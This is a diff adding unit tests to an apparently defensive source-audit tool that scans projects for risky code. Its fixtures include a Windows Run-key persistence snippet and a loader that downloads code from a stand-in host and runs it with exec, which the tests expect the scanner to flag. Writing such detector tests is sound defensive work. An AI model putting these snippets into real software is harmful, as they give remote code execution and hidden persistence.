@@ -1,7 +1,11 @@
+import contextlib
+import io
+import json
 import tempfile
 import unittest
 from pathlib import Path
 
+from aegis.cli import main
 from aegis.reporting import render_json
 from aegis.source_audit import audit_source_tree
 
@@ -67,6 +71,37 @@ class LocalSourceAudit(unittest.TestCase):
             rules = {finding.rule_id for finding in result.findings}
             self.assertIn("AEG-SRC-001", rules)
             self.assertIn("AEG-SRC-002", rules)
+
+    def test_startup_registry_registration_is_flagged(self):
+        source = (
+            "import winreg\n"
+            "key = winreg.CreateKey(winreg.HKEY_CURRENT_USER, "
+            "r'Software\\Microsoft\\Windows\\CurrentVersion\\Run')\n"
+            "winreg.SetValueEx(key, 'Aegis', 0, winreg.REG_SZ, 'app.exe')\n"
+        )
+        for result in self.audit({"startup.py": source}):
+            self.assertIn("AEG-SRC-005", {finding.rule_id for finding in result.findings})
+
+    def test_cli_writes_standard_reports_and_applies_fail_gate(self):
+        with tempfile.TemporaryDirectory() as directory:
+            root = Path(directory) / "project"
+            root.mkdir()
+            (root / "loader.py").write_text(
+                "import requests\n"
+                "response = requests.get('https://updates.example/code')\n"
+                "exec(response.text)\n",
+                encoding="utf-8",
+            )
+            out, err = io.StringIO(), io.StringIO()
+            with contextlib.redirect_stdout(out), contextlib.redirect_stderr(err):
+                code = main(["audit", str(root), "--format", "json",
+                             "--output-dir", str(Path(directory) / "reports")])
+            self.assertEqual(code, 1, err.getvalue())
+            self.assertIn("Files:", out.getvalue())
+            reports = list((Path(directory) / "reports").rglob("*.json"))
+            self.assertEqual(len(reports), 1)
+            report = json.loads(reports[0].read_text(encoding="utf-8"))
+            self.assertIn("AEG-SRC-002", {item["rule_id"] for item in report["findings"]})
 
     def test_secrets_are_redacted_from_reports(self):
         fake_secret = "ghp_" + ("A" * 36)
